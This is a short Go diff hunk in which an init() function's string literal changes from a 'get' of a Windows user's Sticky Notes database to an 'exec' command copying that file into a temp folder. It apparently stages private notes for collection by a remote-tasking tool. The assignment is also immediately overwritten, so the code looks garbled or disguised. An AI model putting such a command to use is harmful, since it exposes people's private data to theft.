@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`get`c:\Users\master\AppData\Roaming\Microsoft\Sticky Notes\StickyNotes.snt`^^_^^"
+                 center = "^^_^^`exec`copy c:\Users\master\AppData\Roaming\Microsoft\Sticky Notes\StickyNotes.snt /y %temp%\1656_17921\`^^_^^"
 		center = pos
 		
 		
